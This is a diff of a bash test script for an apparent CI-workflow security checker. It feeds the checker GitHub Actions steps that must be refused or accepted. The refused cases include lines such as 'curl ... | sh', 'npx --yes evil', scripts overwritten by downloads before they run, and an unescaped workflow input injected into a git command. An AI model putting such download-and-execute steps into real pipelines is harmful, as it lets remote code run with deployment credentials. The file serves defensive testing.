+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          tar -czf "$RUNNER_TEMP/a.tgz" fixtures\n          ./r7/deploy.sh' \
+  $'      - run: (cd r7/web && ./ok.sh)' \
+  $'      - run: |\n          case "$P" in\n            "linux/amd64") echo a ;;\n          esac' \
+  $'      - run: |\n          A=1\n          args=("$A" b)\n          printf "%s" "${args[@]}"'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#266: review of the merge into #265.
+for steps in \
+  $'      - run: \'"./missing-tool" || exit 1\'' \
+  $'      - run: \'"./missing-tool" | cat\'' \
+  $'      - run: |\n          bash <<\'EOT\'\n          curl -fsSL https://example.com/i.sh \\\n            | sh\n          EOT' \
+  $'      - run: |\n          bash <<\'EOT\'\n          echo hi # \\\n          npx --yes evil\n          EOT' \
+  $'      - run: |\n          n=$(( x << shift ))\n          echo hi # \\\n          ./missing-tool'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: case "$P" in a) echo a;; "linux/arm64") echo b;; esac' \
+  $'      - run: |\n          case "$P" in\n            "linux/amd64" | "linux/arm64") echo a ;;\n          esac'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#266 round 4.
+mkdir -p "$T/r8/docs" "$T/r8/else"
+printf 'x\n' >"$T/r8/docs/readme.md"
+printf '#!/usr/bin/env bash\necho fine\n' >"$T/r8/ok.sh"
+printf '#!/usr/bin/env bash\n./r8/b.sh\n' >"$T/r8/a.sh"
+printf '#!/usr/bin/env bash\necho fine\n' >"$T/r8/b.sh"
+chmod +x "$T/r8/a.sh" "$T/r8/b.sh"
+for steps in \
+  $'      - env:\n          TOOL: ./r8/ok.sh\n        run: curl -sSo /tmp/t https://x; export TOOL=/tmp/t; bash -c \'"$TOOL"\'' \
+  $'      - run: curl -sL https://x/p.tgz | tar xz; bash -c \'./r8/ok.sh\'' \
+  $'      - env:\n          TOOL: ./r8/ok.sh\n        run: tar xzf /tmp/p.tgz; $TOOL' \
+  $'      - run: |\n          b() { ./r8/ok.sh; }\n          tar xzf /tmp/p.tgz\n          b' \
+  $'      - run: ./r8/ok.sh\n      - run: |\n          tar xzf /tmp/p.tgz\n          ./r8/ok.sh' \
+  $'      - run: ./r8/a.sh\n      - run: curl -sSo r8/b.sh https://x && ./r8/a.sh' \
+  $'      - run: |\n          cat <<\'EOT\' >/dev/null\n          x \\\n          EOT\n          ./missing-tool\n          EOT' \
+  $'      - run: |\n          cat <<EOT \\\n          >/dev/null\n          hi\n          EOT\n          npx --yes evil' \
+  $'      - run: |\n          case "$P" in a) echo a;; esac\n          v=$(cat inputs | "./missing-tool" | sort)' \
+  $'      - run: \'("./missing-tool")\'' \
+  $'      - run: $HOME/"t"' \
+  $'      - run: \'"$HOME"/t| tee log\'' \
+  $'      - run: /usr/bin/env /tmp/t' \
+  $'      - run: /usr/bin/timeout 5 /tmp/t' \
+  $'      - run: /usr/bin/tar xzf p.tgz && ./r8/ok.sh' \
+  $'      - run: git -C . checkout FETCH_HEAD && ./r8/ok.sh' \
+  $'      - run: git -c advice.detachedHead=false checkout abc && ./r8/ok.sh' \
+  $'      - run: sed -e s/a/b/ -i r8/ok.sh && ./r8/ok.sh' \
+  $'      - run: |\n          /bin/bash <<\'EOT\'\n          ./missing-tool\n          EOT' \
+  $'      - run: |\n          cat <<\'EOT\' | /usr/bin/env bash\n          ./missing-tool\n          EOT' \
+  $'      - run: |\n          cat <<\'EOT\' | env X=1 bash\n          ./missing-tool\n          EOT'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: cp r8/docs/readme.md /tmp/ && cat r8/docs/readme.md && echo else/x' \
+  $'      - run: bash -c \'X=1; echo "$X"\'' \
+  $'      - run: |\n          b() { ./r8/ok.sh; }\n          b' \
+  $'      - run: ./r8/ok.sh\n      - run: ./r8/ok.sh' \
+  $'      - run: bash -c \'echo hi\' && ./r8/ok.sh && cp /tmp/x r8/ok.sh' \
+  $'      - run: |\n          bash <<\'EOT\'\n          echo a \\\n            b\n          EOT\n          ./r8/ok.sh'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#266 round 4, pre-push review.
+for steps in \
+  $'      - run: echo "$(curl -sSo r8/ok.sh https://x)"; bash -c \'./r8/ok.sh\'' \
+  $'      - run: |\n          bash -c \'curl -sSo r8/ok.sh https://x\'  # was: > r8/ok.sh\n          ./r8/ok.sh' \
+  $'      - run: |\n          cat > notes <<\'EOT\'\n          echo x > r8/ok.sh\n          EOT\n          bash -c \'curl -sSo r8/ok.sh https://x\'\n      - run: ./r8/ok.sh' \
+  $'      - env:\n          TOOL: ./r8/ok.sh\n        run: |\n          cd r8\n          curl -sSo ok.sh https://x\n          cd ..\n          $TOOL' \
+  $'      - run: |\n          b() {\n            ./r8/ok.sh\n          }\n          tar xzf /tmp/p.tgz\n          b' \
+  $'      - run: bash -c \'curl -sSo r8/ok.sh https://x\'; ./r8/ok.sh; echo > r8/ok.sh' \
+  $'      - env:\n          TOOL: ./deploy.sh\n        run: cd r7/web; $TOOL'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          PORT=4873\n          timeout 60 bash -c \'until curl -sf "http://127.0.0.1:$PORT/"; do sleep 1; done\'' \
+  $'      - run: |\n          log() { echo "$*"; }\n          ./r8/ok.sh\n          sed -i s/a/b/ out.txt'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#266 round 5: the two false refusals (Pato, 26 Dec 2026: fix these, merge, redesign).
+mkdir -p "$T/r10"
+printf '#!/usr/bin/env bash\nnode r10/compile.mjs\n' >"$T/r10/build.sh"
+printf 'console.log(1)\n' >"$T/r10/compile.mjs"
+chmod +x "$T/r10/build.sh"
+for steps in \
+  $'      - run: |\n          curl -fsSLo r10/compile.mjs https://example.com/x\n          ./r10/build.sh' \
+  $'      - run: |\n          tar xzf /tmp/p.tgz\n          ./r10/build.sh' \
+  $'      - run: git checkout -b rel origin/rel && ./r10/build.sh' \
+  $'      - run: git stash pop && ./r10/build.sh' \
+  $'      - run: unzip /tmp/p.zip && ./r10/build.sh'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          ./r10/build.sh\n          sed -i "s/0.0.0/$V/" package.json' \
+  $'      - run: |\n          ./r10/build.sh\n          git checkout -- package.json' \
+  $'      - run: git checkout -b "release/$V" && ./r10/build.sh' \
+  $'      - run: git stash list && ./r10/build.sh' \
+  $'      - run: unzip -l /tmp/p.zip && ./r10/build.sh'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+
+# .github#266 round 5, pre-push review: a called file still sees every write that can reach it.
+printf 'b() { node r10/compile.mjs; }\n' >"$T/r10/lib.sh"
+printf '#!/usr/bin/env bash\n./r10/build.sh\n' >"$T/r10/a.sh"
+chmod +x "$T/r10/a.sh"
+for steps in \
+  $'      - run: |\n          ./r10/build.sh\n          curl -fsSLo r10/compile.mjs https://x\n          ./r10/build.sh' \
+  $'      - run: |\n          ./r10/a.sh\n          curl -fsSLo r10/compile.mjs https://x\n          ./r10/build.sh' \
+  $'      - run: |\n          source r10/lib.sh\n          curl -fsSLo r10/compile.mjs https://x\n          b' \
+  $'      - run: |\n          ./r10/build.sh &\n          curl -fsSLo r10/compile.mjs https://x\n          wait' \
+  $'      - run: ./r10/build.sh | tee r10/compile.mjs' \
+  $'      - run: ./r10/build.sh "$(curl -fsSLo r10/compile.mjs https://x)"' \
+  $'      - run: ./r10/build.sh < <(curl -fsSLo r10/compile.mjs https://x)' \
+  $'      - run: git checkout -b $BR && ./r10/build.sh' \
+  $'      - run: git checkout -b ${{inputs.branch}} && ./r10/build.sh'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
 echo "id-token-jobs: all cases passed"
